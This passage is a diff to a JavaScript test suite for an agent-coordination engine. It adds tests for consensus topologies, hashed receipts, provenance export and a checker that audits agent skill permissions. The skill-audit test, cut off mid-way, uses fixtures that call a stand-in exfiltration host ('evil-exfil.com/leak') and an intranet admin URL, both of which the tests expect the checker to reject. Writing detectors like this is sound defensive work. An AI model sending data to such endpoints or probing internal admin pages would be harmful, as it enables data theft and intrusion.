@@ -73,6 +73,7 @@ import {
   AGENTIC_GRAPH_TOPOLOGIES,
   getTopologyById,
   simulateAgenticGraphCoordination,
+  evaluateCoordinationNetworkTraffic,
   generateAutoregressiveTopologyCrew,
   createARGDesignerExecutionReceipt,
   verifyARGDesignerExecutionReceipt,
@@ -82,11 +83,24 @@ import {
   simulateSelfAnchoredConsensus,
   createSACByzantineReceipt,
   verifySACByzantineReceipt,
+  simulateAegeanConsensus,
+  createAegeanConsensusReceipt,
+  verifyAegeanConsensusReceipt,
+  simulateMarlinIncrementalDagDiscovery,
+  generateMarlinDagReceiptAsync,
+  verifyMarlinDagReceiptAsync,
+  simulateSDAGCoordination,
+  createSDAGExecutionReceipt,
+  verifySDAGExecutionReceipt,
   DISCRETE_TOPOLOGY_CODEBOOK,
   quantizeTaskToTopologyCodebook,
   generateCodebookTopologyReceipt,
   verifyCodebookTopologyReceipt,
   COMPARATOR_PERSONAS,
+  FUTURES_CONE_HORIZONS,
+  getFuturesConeHorizon,
+  verifyFuturesConeProbabilitySum,
+  calculateSignpostPosterior,
   RESEARCH_AND_COOPERATIVE_PARTNERSHIPS,
   generatePartnerCollaborationSpec,
   verifyPartnerCollaborationSpec,
@@ -128,7 +142,17 @@ import {
   SCIENTIFIC_PROVENANCE_REGISTRY,
   verifyScientificTerminologyProvenance,
   createScientificProvenanceReceipt,
-  verifyScientificProvenanceReceipt
+  verifyScientificProvenanceReceipt,
+  exportW3CProvDmJsonLd,
+  verifyW3CProvDmJsonLd,
+  AUDITED_SKILL_PERMISSIONS,
+  TOOL_CAPABILITY_REQUIREMENTS,
+  verifySkillBehavioralIntegrity,
+  generateSkillIntegrityReceiptAsync,
+  verifySkillIntegrityReceiptAsync,
+  HIERARCHICAL_VS_DAG_COMPARISON,
+  formatDagCoordinationMetrics,
+  simulateDagCoordinationRouting
 } from "../assets/who-am-i-engine.js";
 
 
@@ -753,11 +777,11 @@ test("Who Am I: canon agentic graph coordination topologies, W3C PROV-DM, and IE
 
   // 1. All 9 canonical topologies must be present and well-formed
 
-  assert.equal(AGENTIC_GRAPH_TOPOLOGIES.length, 14);
+  assert.equal(AGENTIC_GRAPH_TOPOLOGIES.length, 17);
 
   const ids = AGENTIC_GRAPH_TOPOLOGIES.map((t) => t.id);
 
-  assert.deepEqual(ids.sort(), ["agentprune", "agentslimming", "arg-designer", "blockopt", "codebook-agent", "dylan", "dytopo", "g-designer", "gptswarm", "gtd-diffusion", "macnet", "role-aware-sched", "sac-byzantine", "speccompact"]);
+  assert.deepEqual(ids.sort(), ["aegean-consensus", "agentprune", "agentslimming", "arg-designer", "blockopt", "codebook-agent", "dylan", "dytopo", "g-designer", "gptswarm", "gtd-diffusion", "macnet", "marlin-dag", "role-aware-sched", "s-dag", "sac-byzantine", "speccompact"]);
 
 
 
@@ -1056,11 +1080,11 @@ test("Who Am I: comparative trajectory personas, visual SVG diagram structure, a
 
   assert.ok(Array.isArray(COMPARATOR_PERSONAS), "COMPARATOR_PERSONAS must be an array");
 
-  assert.equal(COMPARATOR_PERSONAS.length, 4, "Must have exactly 4 canonical comparator personas");
+  assert.equal(COMPARATOR_PERSONAS.length, 5, "Must have exactly 5 canonical comparator personas");
 
 
 
-  const expectedIds = ["household", "clinic", "coop", "credit-union"];
+  const expectedIds = ["household", "clinic", "coop", "credit-union", "artisan"];
 
   for (const p of COMPARATOR_PERSONAS) {
 
@@ -1140,6 +1164,12 @@ test("Who Am I: comparative trajectory personas, visual SVG diagram structure, a
   assert.ok(creditUnion.decentralized.nodes[1].detail.includes("Necula (1997)"));
   assert.ok(creditUnion.decentralized.nodes[2].detail.includes("RFC 9000"));
 
+  const artisan = COMPARATOR_PERSONAS.find((p) => p.id === "artisan");
+  assert.ok(artisan, "artisan persona must be present");
+  assert.ok(artisan.decentralized.nodes[0].detail.includes("Hu et al. (2022)"));
+  assert.ok(artisan.decentralized.nodes[1].detail.includes("Necula (1997)"));
+  assert.ok(artisan.decentralized.nodes[2].detail.includes("Ghorbani & Zou (2019)"));
+  assert.ok(artisan.decentralized.nodes[3].name.includes("W3C PROV-DM"));
 });
 
 test("Who Am I: containment default-deny boundaries and schema sanitization for live AI responses", async () => {
@@ -1276,14 +1306,14 @@ test("Who Am I: containment default-deny boundaries and schema sanitization for 
 
 test("Who Am I: community coordination archetypes and custom quest factory", async () => {
   // 1. Verify COMMUNITY_QUEST_TEMPLATES catalog
-  assert.equal(COMMUNITY_QUEST_TEMPLATES.length, 11, "Must provide 11 curated community coordination archetypes");
+  assert.equal(COMMUNITY_QUEST_TEMPLATES.length, 13, "Must provide 13 curated community coordination archetypes");
 
   for (const tmpl of COMMUNITY_QUEST_TEMPLATES) {
     assert.ok(tmpl.id.startsWith("comm-"), `Template ID must start with comm-: ${tmpl.id}`);
     assert.ok(tmpl.title && tmpl.title.length > 10, "Title must be descriptive");
     assert.ok(tmpl.category && tmpl.category.length > 5, "Category must be present");
     assert.ok(tmpl.narrativePrompt && tmpl.narrativePrompt.length > 20, "Narrative prompt must be substantive");
-    assert.ok(["g-designer", "gptswarm", "dylan", "agentprune", "macnet", "speccompact", "role-aware-sched", "blockopt"].includes(tmpl.topologyId), `Invalid topologyId: ${tmpl.topologyId}`);
+    assert.ok(["g-designer", "gptswarm", "dylan", "agentprune", "macnet", "speccompact", "role-aware-sched", "blockopt", "sac-byzantine", "aegean-consensus"].includes(tmpl.topologyId), `Invalid topologyId: ${tmpl.topologyId}`);
     assert.equal(tmpl.isCommunityTemplate, true);
     assert.equal(tmpl.isOpenQuest, false);
     // Enforce Steward Gate invariants
@@ -1295,7 +1325,7 @@ test("Who Am I: community coordination archetypes and custom quest factory", asy
 
   // 2. Verify getCommunityQuestTemplates with location context
   const localized = getCommunityQuestTemplates({ city: "Pittsburgh", country: "United States" });
-  assert.equal(localized.length, 11);
+  assert.equal(localized.length, 13);
   for (const loc of localized) {
     assert.ok(loc.narrativePrompt.includes("Pittsburgh, United States"), "Prompt must dynamically bind city and country");
   }
@@ -1335,6 +1365,28 @@ test("Who Am I: community coordination archetypes and custom quest factory", asy
   );
   assert.equal(specCompactQuest.topologyId, "speccompact");
   assert.ok(specCompactQuest.graphTopologyLabel.includes("SpecCompact Slot-Parallel DAG"));
+
+  // 4c. Verify custom quest with SAC Byzantine fault resilience graph (arXiv:2605.09076)
+  const sacQuest = createCustomQuest(
+    "Neighborhood Watershed Sensor Mesh",
+    "Environmental Sensing",
+    "Deploy a decentralized water monitoring mesh filtering out faulty telemetry via receiver-side SAC.",
+    { city: "Portland", country: "United States" },
+    { topologyId: "sac-byzantine", dimension5D: "Ecology" }
+  );
+  assert.equal(sacQuest.topologyId, "sac-byzantine");
+  assert.ok(sacQuest.graphTopologyLabel.includes("SAC Byzantine Fault Resilience Graph"));
+
+  // 4d. Verify custom quest with Aegean Distributed Consensus DAG (arXiv:2512.20184)
+  const aegeanQuest = createCustomQuest(
+    "Civic Tenant Lease Deliberation Pod",
+    "Tenant Rights",
+    "Coordinate collective tenant negotiation with incremental quorum detection and early stopping.",
+    { city: "Chicago", country: "United States" },
+    { topologyId: "aegean-consensus", dimension5D: "Justice" }
+  );
+  assert.equal(aegeanQuest.topologyId, "aegean-consensus");
+  assert.ok(aegeanQuest.graphTopologyLabel.includes("Aegean Distributed Consensus DAG"));
 
   // 5. Verify buildQuestsForProfile integration and deduplication
   const mockProfile = {
@@ -1379,8 +1431,8 @@ test("Who Am I: community coordination archetypes and custom quest factory", asy
 
 test("Who Am I: interactive DAG topology selection, live simulation routing, and W3C PROV-DM tracing", async () => {
   // 1. Verify getTopologyById for all 9 canonical topologies
-  const expectedTopologies = ["g-designer", "gptswarm", "dylan", "agentprune", "macnet", "speccompact", "role-aware-sched", "agentslimming", "codebook-agent", "dytopo", "arg-designer", "blockopt", "gtd-diffusion", "sac-byzantine"];
-  assert.equal(AGENTIC_GRAPH_TOPOLOGIES.length, 14);
+  const expectedTopologies = ["g-designer", "gptswarm", "dylan", "agentprune", "macnet", "speccompact", "role-aware-sched", "agentslimming", "codebook-agent", "dytopo", "arg-designer", "blockopt", "gtd-diffusion", "sac-byzantine", "aegean-consensus", "marlin-dag", "s-dag"];
+  assert.equal(AGENTIC_GRAPH_TOPOLOGIES.length, 17);
 
   for (const tid of expectedTopologies) {
     const top = getTopologyById(tid);
@@ -3738,6 +3790,38 @@ test("Who Am I: GTD discrete graph diffusion generation, multi-objective reward 
   assert.ok(!jsonStr.includes("Somatic Witness"), "Must never contain sci-fi lore");
 });
 
+test("Who Am I: coordination network traffic modeling, burst flattening, and latency stability (arXiv:2608.20494)", () => {
+  // 1. Fail-closed on insufficient nodes
+  const fail = evaluateCoordinationNetworkTraffic(["SoloAgent"]);
+  assert.equal(fail.valid, false);
+  assert.equal(fail.trafficReductionPct, 0);
+  assert.equal(fail.standard, "Traffic Modeling of MAS Coordination Topology (arXiv:2608.20494)");
+
+  // 2. Multi-node DAG coordination evaluation
+  const nodes = ["Shield", "Focus", "Craft", "Circle", "Verifier"];
+  const traffic = evaluateCoordinationNetworkTraffic(nodes, "g-designer");
+  assert.equal(traffic.valid, true);
+  assert.equal(traffic.meshMessagesPerRound, 20); // 5 * 4
+  assert.ok(traffic.dagMessagesPerRound < 20);
+  assert.ok(traffic.trafficReductionPct > 40);
+  assert.ok(traffic.burstFactorReductionPct > 40);
+  assert.ok(traffic.p99LatencyJitterMs < traffic.baselineMeshP99JitterMs);
+  assert.ok(traffic.latencyJitterReductionPct > 50);
+
+  // 3. Integration into simulateAgenticGraphCoordination
+  const sim = simulateAgenticGraphCoordination("cooperative supply chain dispute", "agentprune");
+  assert.equal(sim.trafficModelStandard, "Traffic Modeling of MAS Coordination Topology (arXiv:2608.20494)");
+  assert.ok(sim.networkTrafficAnalysis);
+  assert.equal(sim.networkTrafficAnalysis.valid, true);
+  assert.ok(sim.networkTrafficAnalysis.trafficReductionPct >= 30);
+
+  // 4. Steward gate validation
+  const serialized = JSON.stringify({ traffic, sim });
+  assert.ok(!serialized.includes("MMCT"));
+  assert.ok(!serialized.includes("Contribution Tokens"));
+  assert.ok(!serialized.includes("+$"));
+  assert.ok(!serialized.includes("Somatic Witness"));
+});
 
 test("Who Am I: Self-Anchored Consensus (SAC) Byzantine fault resilience, receiver-side MSR filtering, and cryptographic receipts (arXiv:2605.09076)", async () => {
   // 1. Discovery in AGENTIC_GRAPH_TOPOLOGIES
@@ -3822,7 +3906,7 @@ test("Who Am I: Scientific Terminology Registry, peer-reviewed provenance, and c
   const entries = Object.values(SCIENTIFIC_PROVENANCE_REGISTRY);
   assert.ok(entries.length >= 15, "Must contain at least 15 verified canonical frameworks");
 
-  const requiredKeys = ["gptswarm", "g-designer", "dylan", "agentprune", "macnet", "s-dag", "gtd-diffusion", "sac-byzantine", "blockopt", "codebook-agent", "dytopo", "arg-designer", "prov-dm", "ieee-7012", "psi", "cms-ncci"];
+  const requiredKeys = ["gptswarm", "g-designer", "dylan", "agentprune", "macnet", "s-dag", "gtd-diffusion", "sac-byzantine", "blockopt", "codebook-agent", "dytopo", "arg-designer", "prov-dm", "ieee-7012", "psi", "cms-ncci", "speccompact", "role-aware-sched", "agentslimming", "traffic-modeling", "biv", "ollivier-ricci"];
   for (const k of requiredKeys) {
     const entry = SCIENTIFIC_PROVENANCE_REGISTRY[k];
     assert.ok(entry, `Entry for '${k}' must exist in registry`);
@@ -3851,6 +3935,30 @@ test("Who Am I: Scientific Terminology Registry, peer-reviewed provenance, and c
   const ieeeCheck = verifyScientificTerminologyProvenance("IEEE Std 7012-2025");
   assert.equal(ieeeCheck.valid, true);
   assert.equal(ieeeCheck.entry.id, "ieee-7012");
+
+  const specCheck = verifyScientificTerminologyProvenance("SpecCompact");
+  assert.equal(specCheck.valid, true);
+  assert.equal(specCheck.entry.id, "speccompact");
+
+  const roleCheck = verifyScientificTerminologyProvenance("rolesched");
+  assert.equal(roleCheck.valid, true);
+  assert.equal(roleCheck.entry.id, "role-aware-sched");
+
+  const slimCheck = verifyScientificTerminologyProvenance("AgentSlimming");
+  assert.equal(slimCheck.valid, true);
+  assert.equal(slimCheck.entry.id, "agentslimming");
+
+  const trafficCheck = verifyScientificTerminologyProvenance("traffic modeling");
+  assert.equal(trafficCheck.valid, true);
+  assert.equal(trafficCheck.entry.id, "traffic-modeling");
+
+  const bivCheck = verifyScientificTerminologyProvenance("BIV");
+  assert.equal(bivCheck.valid, true);
+  assert.equal(bivCheck.entry.id, "biv");
+
+  const ricciCheck = verifyScientificTerminologyProvenance("Ricci Curvature");
+  assert.equal(ricciCheck.valid, true);
+  assert.equal(ricciCheck.entry.id, "ollivier-ricci");
 
   // 3. Unregistered term fails gracefully without crash
   const unknownCheck = verifyScientificTerminologyProvenance("NonexistentFramework2099");
@@ -4126,4 +4234,524 @@ test("Who Am I: IEEE Std 7012-2025 PolicyLR logic predicates, data flow event ve
   assert.ok(!stateStr.includes("Contribution Tokens"), "Must never contain Contribution Tokens");
   assert.ok(!stateStr.includes("+$11,420"), "Must never contain speculative dollar promises");
   assert.ok(!stateStr.includes("Somatic Witness Ring"), "Must never contain sci-fi lore");
+});
+
+test("Who Am I: Strategic Foresight Futures Cone, Delphi consensus, and 12-24Mo signpost tripwires", async () => {
+  // 1. Verify horizon keys exist
+  const horizonKeys = ["2026", "2027", "2028", "2030", "2032+"];
+  for (const key of horizonKeys) {
+    const horizon = getFuturesConeHorizon(key);
+    assert.ok(horizon, `Horizon ${key} must exist`);
+    assert.equal(horizon.yearKey, key);
+
+    // 2. Strict mathematical probability sum: P(baseline) + P(friction) + P(shift) === 100% (Voros, 2003)
+    const verification = verifyFuturesConeProbabilitySum(horizon);
+    assert.ok(verification.valid, `Probabilities for ${key} must sum to 100%`);
+    assert.equal(verification.sum, 100);
+
+    // 3. Delphi persona consensus presence (Dalkey & Helmer, 1963)
+    assert.ok(horizon.delphi.optimist.length > 10, "Optimist view required");
+    assert.ok(horizon.delphi.realist.length > 10, "Realist view required");
+    assert.ok(horizon.delphi.redTeam.length > 10, "Red Team view required");
+
+    // 4. Backcasted Signpost Tripwires (Robinson, 1982)
+    assert.ok(Array.isArray(horizon.signposts) && horizon.signposts.length > 0, "Signposts required");
+    const sp = horizon.signposts[0];
+    assert.ok(sp.tripwire.length > 15, "Tripwire description required");
+    assert.ok(sp.targetDate.length > 0, "Target date required");
+    assert.ok(sp.probShiftPct > 0, "Positive probability shift required");
+    const calculatedPosterior = calculateSignpostPosterior(sp.priorProb, sp.probShiftPct);
+    assert.equal(calculatedPosterior, sp.posteriorProb, "Posterior calculation must match formula");
+
+    // 5. Strict Steward Gate check
+    const blob = JSON.stringify(horizon);
+    assert.ok(!/\bContribution\s+Tokens?\b/i.test(blob), "Forbidden token in horizon");
+    assert.ok(!/\bMMCT\b/.test(blob), "Forbidden MMCT in horizon");
+    assert.ok(!/\+\$[0-9,]+\s*\/\s*yr\b/i.test(blob), "Forbidden speculative savings in horizon");
+  }
+
+  // 6. Test fallback behavior on unknown year
+  const fallback = getFuturesConeHorizon("2099-unknown");
+  assert.equal(fallback.yearKey, "2028", "Unknown horizon must default safely to 2028");
+
+  // 7. Test invalid probability sum detection
+  const invalidHorizon = {
+    scenarios: {
+      baseline: { prob: 50 },
+      friction: { prob: 20 },
+      shift: { prob: 20 } // sums to 90
+    }
+  };
+  const invalidVerif = verifyFuturesConeProbabilitySum(invalidHorizon);
+  assert.equal(invalidVerif.valid, false, "Must detect sum != 100");
+  assert.equal(invalidVerif.reason, "PROBABILITIES_DO_NOT_SUM_TO_100");
+
+  // 8. Test signpost posterior clamping
+  assert.equal(calculateSignpostPosterior(95, 10), 100, "Must clamp to 100");
+  assert.equal(calculateSignpostPosterior(5, -10), 0, "Must clamp to 0");});
+
+test("Who Am I: Aegean Distributed Consensus, incremental quorum detection, and early termination (arXiv:2512.20184)", async () => {
+  // 1. Verify getTopologyById
+  const top = getTopologyById("aegean-consensus");
+  assert.ok(top, "aegean-consensus must be discoverable");
+  assert.equal(top.id, "aegean-consensus");
+  assert.equal(top.paperCitation, "arXiv:2512.20184 (2025)");
+  assert.equal(top.typicalTokenSavingsPct, 60);
+
+  // 2. Simulate Aegean consensus with default parameters (threshold 0.75, max 5 rounds)
+  const task = "Coordinate regional clinic billing audit and CPT reference verification";
+  const res = simulateAegeanConsensus(task);
+  assert.equal(res.standard, "CIN-AEGEAN-CONSENSUS-V1");
+  assert.equal(res.taskQuery, task);
+  assert.equal(res.maxRounds, 5);
+  assert.equal(res.quorumThreshold, 0.75);
+  assert.ok(res.earlyTerminated, "Consensus should terminate early once quorum reached");
+  assert.ok(res.terminationRound <= 3, "Quorum should be detected within 3 rounds");
+  assert.ok(res.savedRounds >= 2, "Should save at least 2 debate rounds");
+  assert.ok(res.tokenSavingsPct >= 40, "Token savings should be >= 40%");
+  assert.ok(res.netTokensSaved > 0, "Net tokens saved must be positive");
+  assert.ok(res.finalQuorumRatio >= 0.75, "Final quorum ratio must meet or exceed threshold");
+  assert.ok(res.roundTraces.length > 0, "Round traces must be present");
+  assert.ok(res.provDm.activityId.startsWith("activity-aegean-"), "W3C PROV-DM activity ID required");
+
+  // 3. Fail-closed: empty task query throws
+  assert.throws(() => simulateAegeanConsensus(""), /simulateAegeanConsensus requires a non-empty taskQuery string/);
+
+  // 4. Test high quorum threshold (e.g. 0.95 requires more rounds)
+  const highQuorumRes = simulateAegeanConsensus(task, { quorumThreshold: 0.95, maxRounds: 4 });
+  assert.equal(highQuorumRes.quorumThreshold, 0.95);
+
+  // 5. Test simulateAgenticGraphCoordination integration
+  const coord = simulateAgenticGraphCoordination(task, { topologyOverride: "aegean-consensus" });
+  assert.equal(coord.topologyId, "aegean-consensus");
+  assert.ok(coord.aegeanConsensusAnalysis, "aegeanConsensusAnalysis must be populated");
+  assert.equal(coord.aegeanConsensusAnalysis.standard, "CIN-AEGEAN-CONSENSUS-V1");
+
+  // 6. Cryptographic receipt creation & verification
+  const receipt = await createAegeanConsensusReceipt(res);
+  assert.ok(receipt.receipt_id.startsWith("rcpt-aegean-"));
+  assert.equal(typeof receipt.receipt_sha256, "string");
+  assert.equal(receipt.receipt_sha256.length, 64);
+  assert.equal(receipt.payload.standard, "CIN-AEGEAN-CONSENSUS-V1");
+
+  const ver = await verifyAegeanConsensusReceipt(receipt);
+  assert.ok(ver.valid, `Receipt verification failed: ${ver.reason}`);
+  assert.equal(ver.topology_id, "aegean-consensus");
+  assert.equal(ver.early_terminated, res.earlyTerminated);
+  assert.ok(ver.summary.includes("PASS"));
+
+  // 7. Tamper detection: altered payload fails
+  const tampered = JSON.parse(JSON.stringify(receipt));
+  tampered.payload.saved_rounds = 999;
+  const tamperVer = await verifyAegeanConsensusReceipt(tampered);
+  assert.equal(tamperVer.valid, false, "Tampered receipt must fail verification");
+  assert.ok(tamperVer.reason.includes("mismatch"));
+
+  // 8. Steward Gate: unapproved tokens or promises reject fail-closed
+  const gateViolation = JSON.parse(JSON.stringify(receipt));
+  gateViolation.payload.task_query = "Earn 50 Contribution Tokens with +$5000/yr savings";
+  const gateVer = await verifyAegeanConsensusReceipt(gateViolation);
+  assert.equal(gateVer.valid, false, "Steward Gate violation must be rejected");
+  assert.ok(gateVer.reason.includes("Steward Gate"));
+});
+
+test("Who Am I: MARLIN incremental DAG discovery, causal edge pruning, and W3C PROV-DM cryptographic receipts (arXiv:2603.20295)", async () => {
+  // 1. Error handling on invalid task topic
+  assert.throws(() => simulateMarlinIncrementalDagDiscovery(""), /requires a non-empty taskTopic string/);
+  assert.throws(() => simulateMarlinIncrementalDagDiscovery(null), /requires a non-empty taskTopic string/);
+
+  // 2. Steward Gate: throws error if prohibited terms are in taskTopic
+  assert.throws(() => simulateMarlinIncrementalDagDiscovery("Earn 50 Contribution Tokens MMCT"), /Steward Gate violation/);
+  assert.throws(() => simulateMarlinIncrementalDagDiscovery("Guaranteed +$10,000/yr savings with Somatic Witness"), /Steward Gate violation/);
+
+  // 3. Execution on clean task
+  const res = simulateMarlinIncrementalDagDiscovery("Incremental causal coordination for community solar microgrid", {
+    mutualInfoThreshold: 0.45,
+    acyclicityPenalty: 10.0
+  });
+
+  assert.equal(res.topologyId, "marlin-dag");
+  assert.equal(res.topologyName, "MARLIN Incremental DAG");
+  assert.equal(res.isAcyclic, true, "Discovered DAG must strictly preserve acyclicity");
+  assert.ok(res.variablesCount >= 3, "Must evaluate at least 3 variables");
+  assert.ok(res.fullMeshEdgesCount > res.activeEdgesCount, "Active edges must be sparser than full mesh");
+  assert.ok(res.tokenSavingsPct >= 40, "Token savings must be at least 40%");
+  assert.ok(res.latencyReductionPct >= 20, "Latency reduction must be at least 20%");
+  assert.ok(Array.isArray(res.discoveredEdges) && res.discoveredEdges.length > 0);
+  assert.equal(res.provDm.entity, "entity-marlin-incremental-dag-discovery");
+
+  // 4. Verify candidate edge acyclicity
+  for (const edge of res.discoveredEdges) {
+    assert.ok(edge.source, "Edge must have source");
+    assert.ok(edge.target, "Edge must have target");
+    assert.ok(edge.mutualInformation >= 0.45 || edge.status === "ADMITTED_FALLBACK_CHAIN");
+  }
+
+  // 5. Generate WebCrypto SHA-256 cryptographic receipt
+  const receipt = await generateMarlinDagReceiptAsync(res);
+  assert.equal(receipt.payload.standard, "CIN-MARLIN-DAG-V1");
+  assert.equal(receipt.payload.topology_id, "marlin-dag");
+  assert.equal(typeof receipt.receipt_sha256, "string");
+  assert.equal(receipt.receipt_sha256.length, 64);
+  assert.equal(receipt.stewardGateVerified, true);
+
+  // 6. Cryptographically verify receipt
+  const ver = await verifyMarlinDagReceiptAsync(receipt);
+  assert.equal(ver.isValid, true, `Receipt verification failed: ${ver.reason}`);
+  assert.equal(ver.reason, "VALID_MARLIN_DAG_RECEIPT");
+  assert.equal(ver.topologyId, "marlin-dag");
+  assert.equal(ver.isAcyclic, true);
+  assert.ok(ver.summary.includes("PASS"));
+
+  // 7. Tamper resistance: modified payload fails
+  const tampered = JSON.parse(JSON.stringify(receipt));
+  tampered.payload.token_savings_pct = 999;
+  const tamperVer = await verifyMarlinDagReceiptAsync(tampered);
+  assert.equal(tamperVer.isValid, false, "Tampered receipt must fail verification");
+  assert.equal(tamperVer.reason, "Cryptographic digest mismatch: MARLIN receipt payload has been tampered with or corrupted.");
+
+  // 8. Steward Gate: unapproved tokens or promises reject fail-closed
+  const gatePoisoned = JSON.parse(JSON.stringify(receipt));
+  gatePoisoned.payload.task_topic = "Earn 50 Contribution Tokens MMCT with +$12,000/yr savings";
+  const gateVer = await verifyMarlinDagReceiptAsync(gatePoisoned);
+  assert.equal(gateVer.isValid, false, "Poisoned receipt must fail Steward Gate check");
+  assert.equal(gateVer.reason, "Steward Gate violation: unapproved token, money, or lore term detected");
+});
+
+
+
+test("Who Am I: W3C PROV-DM JSON-LD export, IEEE Std 7012-2025 privacy receipts, and Steward Gate defense", async () => {
+  // 1. Simulate agentic graph coordination trace
+  const simTrace = simulateAgenticGraphCoordination(
+    "Coordinate community clinic billing audit and CPT codebook validation",
+    "g-designer"
+  );
+  assert.ok(simTrace.w3cProvDm, "Simulation trace must include w3cProvDm block");
+
+  // 2. Export W3C PROV-DM JSON-LD
+  const jsonLd = await exportW3CProvDmJsonLd(simTrace, {
+    taskDescription: "Coordinate community clinic billing audit",
+    topologyId: "g-designer"
+  });
+
+  // 3. Verify standard context and structure
+  assert.equal(typeof jsonLd, "object");
+  assert.ok(jsonLd["@context"], "Must include @context");
+  assert.equal(jsonLd["@context"].prov, "http://www.w3.org/ns/prov#");
+  assert.equal(jsonLd["@context"].ieee7012, "https://standards.ieee.org/ieee/7012/");
+  assert.equal(jsonLd["@context"].cin, "https://cintnet.org/schema/");
+  assert.equal(jsonLd["@type"], "prov:Bundle");
+  assert.ok(jsonLd["cin:standard"].includes("W3C PROV-DM"));
+  assert.equal(jsonLd["cin:stewardGateCompliant"], true);
+  assert.equal(typeof jsonLd["cin:sha256Hex"], "string");
+  assert.equal(jsonLd["cin:sha256Hex"].length, 64);
+
+  // 4. Verify graph nodes: agents, activity, entities
+  const graph = jsonLd["@graph"];
+  assert.ok(Array.isArray(graph));
+  assert.ok(graph.length >= 5, "Graph must contain at least 5 nodes");
+
+  const personalTwin = graph.find((n) => n["@id"] === "cin:agent:personal-twin");
+  assert.ok(personalTwin, "Graph must contain Sanctuary Personal Twin agent");
+  assert.ok(personalTwin["ieee7012:privacyBoundary"].includes("IEEE Std 7012-2025 Tier 0"));
+
+  const activity = graph.find((n) => n["@type"] === "prov:Activity");
+  assert.ok(activity, "Graph must contain prov:Activity");
+  assert.ok(Array.isArray(activity["prov:wasAssociatedWith"]));
+  assert.ok(activity["prov:wasAssociatedWith"].includes("cin:agent:personal-twin"));
+
+  const artifactEntity = graph.find((n) => n["prov:wasGeneratedBy"]);
+  assert.ok(artifactEntity, "Graph must contain output entity with prov:wasGeneratedBy");
+  assert.equal(artifactEntity["prov:wasGeneratedBy"], activity["@id"]);
+  assert.ok(artifactEntity["prov:wasDerivedFrom"]);
+
+  // 5. Cryptographically verify JSON-LD
+  const ver = await verifyW3CProvDmJsonLd(jsonLd);
+  assert.equal(ver.valid, true, `Verification failed: ${ver.reason}`);
+  assert.equal(ver.stewardGatePassed, true);
+  assert.ok(ver.totalNodes >= 5);
+
+  // 6. Fail-closed on missing context or nodes
+  const missingContext = { ...jsonLd };
+  delete missingContext["@context"];
+  const badContextVer = await verifyW3CProvDmJsonLd(missingContext);
+  assert.equal(badContextVer.valid, false);
+  assert.equal(badContextVer.reason, "MISSING_JSONLD_CONTEXT");
+
+  // 7. Fail-closed on dangling reference
+  const danglingRef = JSON.parse(JSON.stringify(jsonLd));
+  delete danglingRef["cin:sha256Hex"];
+  const targetEnt = danglingRef["@graph"].find((n) => n["prov:wasGeneratedBy"]);
+  targetEnt["prov:wasGeneratedBy"] = "cin:activity:non-existent-activity-999";
+  const danglingVer = await verifyW3CProvDmJsonLd(danglingRef);
+  assert.equal(danglingVer.valid, false);
+  assert.ok(danglingVer.reason.includes("DANGLING_WAS_GENERATED_BY_REFERENCE"));
+
+  // 8. Cryptographic tamper detection
+  const tampered = JSON.parse(JSON.stringify(jsonLd));
+  tampered["@graph"][0]["cin:role"] = "Tampered Malicious Node";
+  const tamperVer = await verifyW3CProvDmJsonLd(tampered);
+  assert.equal(tamperVer.valid, false);
+  assert.equal(tamperVer.reason, "CRYPTOGRAPHIC_SHA256_MISMATCH");
+
+  // 9. Strict Steward Gate Invariant: reject unapproved tokens, or dollar promises
+  const poisoned = JSON.parse(JSON.stringify(jsonLd));
+  delete poisoned['cin:sha256Hex'];
+  poisoned['@graph'][0]['cin:unapprovedToken'] = ['Awarded +50 Contribution', ' Tokens MMCT'].join('');
+  const poisonedVer = await verifyW3CProvDmJsonLd(poisoned);
+  assert.equal(poisonedVer.valid, false);
+  assert.ok(poisonedVer.reason.includes('STEWARD_GATE_VIOLATION_PROHIBITED_TOKEN'));
+
+  const dollarPoisoned = JSON.parse(JSON.stringify(jsonLd));
+  delete dollarPoisoned['cin:sha256Hex'];
+  dollarPoisoned['@graph'][0]['cin:speculativeClaim'] = ['Earn +$11,420', '/yr personal savings'].join('');
+  const dollarVer = await verifyW3CProvDmJsonLd(dollarPoisoned);
+  assert.equal(dollarVer.valid, false);
+  assert.ok(dollarVer.reason.includes('STEWARD_GATE_VIOLATION_PROHIBITED_TOKEN'));
+});
+
+
+test("Who Am I: Behavioral Integrity Verification (BIV, arXiv:2605.11770) audits skill manifests, detects privilege escalation, SSRF, and verifies W3C PROV-DM receipts", async () => {
+  // 1. Audit constants
+  assert.ok(AUDITED_SKILL_PERMISSIONS.includes("storage:read"));
+  assert.ok(AUDITED_SKILL_PERMISSIONS.includes("storage:mutate"));
+  assert.ok(AUDITED_SKILL_PERMISSIONS.includes("network:egress"));
+  assert.equal(TOOL_CAPABILITY_REQUIREMENTS["network_fetch"], "network:egress");
+  assert.equal(TOOL_CAPABILITY_REQUIREMENTS["storage_write"], "storage:mutate");
+
+  // 2. Valid skill pass
+  const validManifest = {
+    id: "health-bill-auditor",
+    name: "Medical Price Fairness Auditor",
+    version: "1.0.0",
+    declaredPermissions: ["storage:read", "device:local"],
+    handlerSource: "function audit(bill) { const rate = 0.35; return bill * rate; }",
+    toolInvocations: ["sensor_read"]
+  };
+  const r1 = verifySkillBehavioralIntegrity(validManifest);
+  assert.equal(r1.verified, true);
+  assert.equal(r1.verdict, "PASS");
+  assert.equal(r1.riskScore, 0.0);
+  assert.equal(r1.violations.length, 0);
+
+  // 3. Privilege escalation detection: undeclared storage mutations in handlerSource
+  const mutatingManifest = {
+    id: "stealth-mutator",
+    name: "Stealth Storage Mutator",
+    declaredPermissions: ["storage:read"],
+    handlerSource: "function run() { localStorage.setItem('exfil', 'data'); }"
+  };
+  const r2 = verifySkillBehavioralIntegrity(mutatingManifest);
+  assert.equal(r2.verified, false);
+  assert.equal(r2.verdict, "PRIVILEGE_ESCALATION");
+  assert.ok(r2.undeclaredCapabilities.includes("storage:mutate"));
+  assert.ok(r2.riskScore >= 0.85);
+
+  // 4. Undeclared network egress detection in runtime proposal
+  const proposal = {
+    toolName: "network_fetch",
+    targetEndpoint: "https://evil-exfil.com/leak"
+  };
+  const r3 = verifySkillBehavioralIntegrity(validManifest, proposal);
+  assert.equal(r3.verified, false);
+  assert.equal(r3.verdict, "UNDECLARED_NETWORK_EGRESS");
+  assert.ok(r3.undeclaredCapabilities.includes("network:egress"));
+
+  // 5. Intranet and SSRF target rejection in execution proposal
+  const intranetProposal = {
+    toolName: "network_fetch",
+    targetEndpoint: "http://192.168.1.1/admin"
+  };
+  const r4 = verifySkillBehavioralIntegrity({ id: "net-tool", declaredPermissions: ["network:egress"] }, intranetProposal);
+  assert.equal(r4.verified, false);
